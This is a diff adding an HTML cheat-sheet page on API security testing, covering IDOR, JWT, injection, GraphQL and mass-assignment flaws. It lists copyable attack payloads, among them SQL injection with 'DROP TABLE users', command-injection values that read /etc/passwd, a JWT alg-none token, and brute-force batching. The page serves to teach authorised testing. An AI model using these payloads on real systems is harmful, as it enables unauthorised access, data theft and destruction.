@@ -1,0 +1,815 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>API Security Testing - EthicalHackHub</title>
+    <link rel="stylesheet" href="styles.css">
+    <style>
+        .api-hero {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 30%, #1a2e2e 70%, #1a1a2e 100%);
+            padding: 4rem 2rem;
+            text-align: center;
+            border-bottom: 1px solid #333;
+        }
+
+        .api-hero h1 {
+            font-size: 3rem;
+            background: linear-gradient(135deg, #00e5ff, #a855f7, #ff6b6b);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 0.75rem;
+        }
+
+        .api-container {
+            max-width: 1100px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+
+        .api-nav {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 0.75rem;
+            margin-bottom: 2rem;
+        }
+
+        .api-nav a {
+            padding: 0.625rem 1.25rem;
+            background: rgba(0, 229, 255, 0.1);
+            border: 1px solid rgba(0, 229, 255, 0.3);
+            border-radius: 20px;
+            color: #00e5ff;
+            text-decoration: none;
+            font-size: 0.9rem;
+            transition: all 0.2s;
+        }
+
+        .api-nav a:hover {
+            background: rgba(0, 229, 255, 0.2);
+            transform: translateY(-2px);
+        }
+
+        .section {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 16px;
+            margin-bottom: 1.5rem;
+            overflow: hidden;
+        }
+
+        .section-header {
+            background: rgba(0, 229, 255, 0.1);
+            padding: 1rem 1.5rem;
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .section-header:hover {
+            background: rgba(0, 229, 255, 0.15);
+        }
+
+        .section-title {
+            color: #00e5ff;
+            font-size: 1.1rem;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+        }
+
+        .toggle-icon {
+            color: #666;
+            transition: transform 0.3s;
+        }
+
+        .section.open .toggle-icon {
+            transform: rotate(180deg);
+        }
+
+        .section-content {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.3s ease;
+        }
+
+        .section.open .section-content {
+            max-height: 8000px;
+        }
+
+        .section-body {
+            padding: 1.5rem;
+        }
+
+        .vuln-grid {
+            display: grid;
+            gap: 1rem;
+        }
+
+        .vuln-card {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 12px;
+            overflow: hidden;
+        }
+
+        .vuln-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 1rem;
+            background: rgba(255, 71, 87, 0.1);
+            border-bottom: 1px solid #333;
+        }
+
+        .vuln-name {
+            color: #ff6b6b;
+            font-weight: 600;
+        }
+
+        .owasp-tag {
+            background: rgba(168, 85, 247, 0.2);
+            color: #a855f7;
+            padding: 0.25rem 0.625rem;
+            border-radius: 4px;
+            font-size: 0.7rem;
+        }
+
+        .vuln-body {
+            padding: 1rem;
+        }
+
+        .vuln-desc {
+            color: #aaa;
+            font-size: 0.9rem;
+            margin-bottom: 1rem;
+            line-height: 1.5;
+        }
+
+        .example-block {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 8px;
+            margin-bottom: 0.75rem;
+            overflow: hidden;
+        }
+
+        .example-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0.625rem 1rem;
+            background: rgba(0, 0, 0, 0.3);
+            border-bottom: 1px solid #333;
+        }
+
+        .example-label {
+            color: #feca57;
+            font-size: 0.8rem;
+            font-weight: 600;
+        }
+
+        .copy-btn {
+            background: rgba(0, 255, 135, 0.2);
+            border: none;
+            border-radius: 4px;
+            color: #00ff87;
+            padding: 0.25rem 0.625rem;
+            cursor: pointer;
+            font-size: 0.7rem;
+        }
+
+        .example-code {
+            padding: 0.75rem 1rem;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 0.8rem;
+            color: #00ff87;
+            overflow-x: auto;
+            white-space: pre-wrap;
+        }
+
+        .tip-box {
+            background: rgba(0, 255, 135, 0.1);
+            border: 1px solid rgba(0, 255, 135, 0.3);
+            border-radius: 8px;
+            padding: 1rem;
+            margin-top: 0.75rem;
+        }
+
+        .tip-box h4 {
+            color: #00ff87;
+            margin: 0 0 0.375rem;
+            font-size: 0.85rem;
+        }
+
+        .tip-box p {
+            color: #aaa;
+            margin: 0;
+            font-size: 0.8rem;
+        }
+
+        .method-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(120px, 1fr));
+            gap: 0.75rem;
+            margin-bottom: 1rem;
+        }
+
+        .method-badge {
+            text-align: center;
+            padding: 0.75rem;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 0.85rem;
+        }
+
+        .method-badge.get {
+            background: rgba(0, 229, 255, 0.2);
+            color: #00e5ff;
+        }
+
+        .method-badge.post {
+            background: rgba(0, 255, 135, 0.2);
+            color: #00ff87;
+        }
+
+        .method-badge.put {
+            background: rgba(254, 202, 87, 0.2);
+            color: #feca57;
+        }
+
+        .method-badge.delete {
+            background: rgba(255, 71, 87, 0.2);
+            color: #ff4757;
+        }
+
+        .method-badge.patch {
+            background: rgba(168, 85, 247, 0.2);
+            color: #a855f7;
+        }
+
+        .checklist {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .checklist li {
+            padding: 0.625rem 0;
+            border-bottom: 1px solid #333;
+            color: #aaa;
+            display: flex;
+            align-items: flex-start;
+            gap: 0.75rem;
+        }
+
+        .checklist li:last-child {
+            border-bottom: none;
+        }
+
+        .check-icon {
+            color: #00ff87;
+            flex-shrink: 0;
+        }
+
+        .tool-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 1rem;
+        }
+
+        .tool-card {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 1rem;
+        }
+
+        .tool-card h4 {
+            color: #00e5ff;
+            margin: 0 0 0.5rem;
+        }
+
+        .tool-card p {
+            color: #888;
+            margin: 0;
+            font-size: 0.85rem;
+        }
+
+        .payload-section {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 1rem;
+            margin-top: 1rem;
+        }
+
+        .payload-section h4 {
+            color: #feca57;
+            margin: 0 0 0.75rem;
+        }
+
+        .payload-code {
+            background: rgba(0, 0, 0, 0.3);
+            padding: 0.75rem;
+            border-radius: 6px;
+            font-family: monospace;
+            font-size: 0.8rem;
+            color: #00ff87;
+            margin-bottom: 0.5rem;
+            overflow-x: auto;
+        }
+
+        @media (max-width: 768px) {
+            .api-hero h1 {
+                font-size: 2rem;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header class="header">
+        <nav class="nav-container">
+            <a href="index.html" class="logo">🔥 EthicalHackHub</a>
+            <div class="nav-links">
+                <a href="index.html">Home</a>
+                <a href="dashboard.html">Dashboard</a>
+                <a href="api-security.html" class="active">API Security</a>
+                <a href="login.html" class="btn-login">Login</a>
+            </div>
+        </nav>
+    </header>
+
+    <section class="api-hero">
+        <h1>🔐 API Security Testing</h1>
+        <p style="color: #aaa; max-width: 600px; margin: 0 auto;">Complete guide to testing REST APIs and GraphQL for
+            vulnerabilities.</p>
+    </section>
+
+    <div class="api-container">
+        <!-- Quick Navigation -->
+        <div class="api-nav">
+            <a href="#rest">REST APIs</a>
+            <a href="#graphql">GraphQL</a>
+            <a href="#auth">Authentication</a>
+            <a href="#injection">Injection</a>
+            <a href="#bola">BOLA/IDOR</a>
+            <a href="#tools">Tools</a>
+        </div>
+
+        <!-- HTTP Methods -->
+        <div class="section open" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">📡 HTTP Methods & Testing</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="method-grid">
+                        <div class="method-badge get">GET</div>
+                        <div class="method-badge post">POST</div>
+                        <div class="method-badge put">PUT</div>
+                        <div class="method-badge delete">DELETE</div>
+                        <div class="method-badge patch">PATCH</div>
+                    </div>
+
+                    <ul class="checklist">
+                        <li><span class="check-icon">✓</span>Test all HTTP methods on each endpoint</li>
+                        <li><span class="check-icon">✓</span>Check for method override headers (X-HTTP-Method-Override)
+                        </li>
+                        <li><span class="check-icon">✓</span>Test OPTIONS requests for CORS misconfiguration</li>
+                        <li><span class="check-icon">✓</span>Look for undocumented endpoints</li>
+                        <li><span class="check-icon">✓</span>Check response headers for information disclosure</li>
+                    </ul>
+
+                    <div class="example-block">
+                        <div class="example-header">
+                            <span class="example-label">cURL - Test All Methods</span>
+                            <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                        </div>
+                        <div class="example-code">curl -X GET https://api.example.com/users/1
+                            curl -X POST https://api.example.com/users -d '{"name":"test"}'
+                            curl -X PUT https://api.example.com/users/1 -d '{"name":"updated"}'
+                            curl -X DELETE https://api.example.com/users/1
+                            curl -X OPTIONS https://api.example.com/users -i</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- BOLA/IDOR -->
+        <div class="section" id="bola" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🎯 BOLA / IDOR (API1:2023)</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="vuln-card">
+                        <div class="vuln-header">
+                            <span class="vuln-name">Broken Object Level Authorization</span>
+                            <span class="owasp-tag">OWASP API #1</span>
+                        </div>
+                        <div class="vuln-body">
+                            <p class="vuln-desc">Access other users' resources by changing IDs in API requests. Most
+                                common API vulnerability!</p>
+
+                            <div class="example-block">
+                                <div class="example-header">
+                                    <span class="example-label">Original Request</span>
+                                </div>
+                                <div class="example-code">GET /api/v1/users/100/profile
+                                    Authorization: Bearer &lt;token_for_user_100&gt;</div>
+                            </div>
+
+                            <div class="example-block">
+                                <div class="example-header">
+                                    <span class="example-label">Attack - Change ID</span>
+                                    <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                </div>
+                                <div class="example-code">GET /api/v1/users/101/profile
+                                    Authorization: Bearer &lt;token_for_user_100&gt;</div>
+                            </div>
+
+                            <div class="tip-box">
+                                <h4>🎯 Testing Tips</h4>
+                                <p>• Try sequential IDs (100, 101, 102...)
+                                    • Try UUIDs from other users
+                                    • Test with different HTTP methods
+                                    • Check nested resources (/users/100/orders/5 → /users/101/orders/5)</p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="payload-section">
+                        <h4>Common IDOR Locations</h4>
+                        <div class="payload-code">/api/users/{id}
+                            /api/orders/{order_id}
+                            /api/files/{file_id}/download
+                            /api/accounts/{account_id}/transactions
+                            /api/v1/admin/users/{user_id}</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Authentication -->
+        <div class="section" id="auth" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🔑 Authentication Testing (API2:2023)</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="vuln-grid">
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">JWT Vulnerabilities</span>
+                                <span class="owasp-tag">Auth</span>
+                            </div>
+                            <div class="vuln-body">
+                                <p class="vuln-desc">Test for JWT algorithm confusion, weak secrets, and manipulation.
+                                </p>
+
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">Algorithm None Attack</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code"># Change header to {"alg": "none"}
+                                        # Remove signature
+                                        eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyIjoiYWRtaW4ifQ.</div>
+                                </div>
+
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">RS256 to HS256</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code"># Get public key
+                                        # Change alg from RS256 to HS256
+                                        # Sign with public key as HMAC secret</div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">API Key Testing</span>
+                                <span class="owasp-tag">Auth</span>
+                            </div>
+                            <div class="vuln-body">
+                                <p class="vuln-desc">Check for exposed or weak API keys.</p>
+                                <ul class="checklist">
+                                    <li><span class="check-icon">✓</span>Check for keys in URL parameters</li>
+                                    <li><span class="check-icon">✓</span>Look for keys in JavaScript files</li>
+                                    <li><span class="check-icon">✓</span>Test without authentication</li>
+                                    <li><span class="check-icon">✓</span>Try common/default API keys</li>
+                                </ul>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">Rate Limiting Bypass</span>
+                                <span class="owasp-tag">Brute Force</span>
+                            </div>
+                            <div class="vuln-body">
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">Header Manipulation</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">X-Forwarded-For: 127.0.0.1
+                                        X-Real-IP: 127.0.0.1
+                                        X-Originating-IP: 127.0.0.1
+                                        X-Remote-IP: 127.0.0.1
+                                        X-Client-IP: 127.0.0.1</div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Injection -->
+        <div class="section" id="injection" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">💉 Injection Attacks (API3:2023)</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="vuln-grid">
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">NoSQL Injection</span>
+                                <span class="owasp-tag">Injection</span>
+                            </div>
+                            <div class="vuln-body">
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">MongoDB Operators</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">{"username": {"$ne": ""}, "password": {"$ne": ""}}
+                                        {"username": {"$regex": "admin"}, "password": {"$ne": ""}}
+                                        {"username": "admin", "password": {"$gt": ""}}</div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">SQL Injection in JSON</span>
+                                <span class="owasp-tag">Injection</span>
+                            </div>
+                            <div class="vuln-body">
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">JSON SQLi Payloads</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">{"id": "1 OR 1=1"}
+                                        {"id": "1; DROP TABLE users--"}
+                                        {"id": "1 UNION SELECT * FROM users--"}
+                                        {"search": "test' OR '1'='1"}</div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">Command Injection</span>
+                                <span class="owasp-tag">Injection</span>
+                            </div>
+                            <div class="vuln-body">
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">API Command Injection</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">{"filename": "test.txt; cat /etc/passwd"}
+                                        {"url": "https://example.com; whoami"}
+                                        {"ip": "127.0.0.1; id"}</div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- GraphQL -->
+        <div class="section" id="graphql" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🔮 GraphQL Security</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="vuln-grid">
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">Introspection Query</span>
+                                <span class="owasp-tag">Recon</span>
+                            </div>
+                            <div class="vuln-body">
+                                <p class="vuln-desc">Query the schema to discover all types, queries, and mutations.</p>
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">Full Introspection</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">{__schema{types{name,fields{name,args{name,type{name}}}}}}
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">Batching Attack</span>
+                                <span class="owasp-tag">DoS</span>
+                            </div>
+                            <div class="vuln-body">
+                                <p class="vuln-desc">Send multiple queries in a single request to bypass rate limiting.
+                                </p>
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">Batch Query</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">[
+                                        {"query": "mutation { login(user:\"admin\", pass:\"pass1\") }"},
+                                        {"query": "mutation { login(user:\"admin\", pass:\"pass2\") }"},
+                                        {"query": "mutation { login(user:\"admin\", pass:\"pass3\") }"}
+                                        ]</div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">Nested Query DoS</span>
+                                <span class="owasp-tag">DoS</span>
+                            </div>
+                            <div class="vuln-body">
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">Deep Nesting</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">{user{friends{friends{friends{friends{friends{name}}}}}}}
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="vuln-card">
+                            <div class="vuln-header">
+                                <span class="vuln-name">Field Suggestion</span>
+                                <span class="owasp-tag">Recon</span>
+                            </div>
+                            <div class="vuln-body">
+                                <p class="vuln-desc">Use invalid field names to get suggestions.</p>
+                                <div class="example-block">
+                                    <div class="example-header">
+                                        <span class="example-label">Get Suggestions</span>
+                                        <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                    </div>
+                                    <div class="example-code">{user{passwor}}
+                                        # Response: "Did you mean 'password'?"</div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Mass Assignment -->
+        <div class="section" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">📦 Mass Assignment (API6:2023)</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="vuln-card">
+                        <div class="vuln-header">
+                            <span class="vuln-name">Excessive Data Exposure</span>
+                            <span class="owasp-tag">OWASP API #6</span>
+                        </div>
+                        <div class="vuln-body">
+                            <p class="vuln-desc">Add extra fields to modify sensitive properties.</p>
+
+                            <div class="example-block">
+                                <div class="example-header">
+                                    <span class="example-label">Normal Request</span>
+                                </div>
+                                <div class="example-code">PUT /api/users/100
+                                    {"name": "John", "email": "john@example.com"}</div>
+                            </div>
+
+                            <div class="example-block">
+                                <div class="example-header">
+                                    <span class="example-label">Attack - Add Fields</span>
+                                    <button class="copy-btn" onclick="copyCode(this, event)">📋</button>
+                                </div>
+                                <div class="example-code">PUT /api/users/100
+                                    {
+                                    "name": "John",
+                                    "email": "john@example.com",
+                                    "role": "admin",
+                                    "isAdmin": true,
+                                    "credits": 99999
+                                    }</div>
+                            </div>
+
+                            <div class="tip-box">
+                                <h4>🎯 Fields to Try</h4>
+                                <p>role, isAdmin, admin, verified, active, credits, balance, premium, permissions,
+                                    userId, accountType</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Tools -->
+        <div class="section" id="tools" onclick="toggleSection(this)">
+            <div class="section-header">
+                <span class="section-title">🛠️ API Security Tools</span>
+                <span class="toggle-icon">▼</span>
+            </div>
+            <div class="section-content">
+                <div class="section-body">
+                    <div class="tool-grid">
+                        <div class="tool-card">
+                            <h4>Postman</h4>
+                            <p>API testing and documentation platform</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Burp Suite</h4>
+                            <p>Intercept and modify API requests</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>jwt_tool</h4>
+                            <p>JWT testing and exploitation</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>GraphQL Voyager</h4>
+                            <p>Visualize GraphQL schemas</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Arjun</h4>
+                            <p>Hidden parameter discovery</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>Kiterunner</h4>
+                            <p>API endpoint discovery</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>mitmproxy</h4>
+                            <p>Interactive HTTP proxy</p>
+                        </div>
+                        <div class="tool-card">
+                            <h4>ffuf</h4>
+                            <p>Fast web fuzzer for API endpoints</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer
+        style="background: #0d1117; padding: 2rem; text-align: center; border-top: 1px solid #333; margin-top: 2rem;">
+        <p style="color: #666;">© 2026 EthicalHackHub. Test APIs Responsibly! 🔐</p>
+    </footer>
+
+    <script>
+        function toggleSection(section) {
+            if (event.target.tagName === 'A' || event.target.classList.contains('copy-btn')) return;
+            section.classList.toggle('open');
+        }
+
+        function copyCode(btn, e) {
+            e.stopPropagation();
+            const code = btn.closest('.example-block').querySelector('.example-code').textContent;
+            navigator.clipboard.writeText(code);
+            btn.textContent = '✅';
+            setTimeout(() => { btn.textContent = '📋'; }, 2000);
+        }
+    </script>
+</body>
+
+</html>
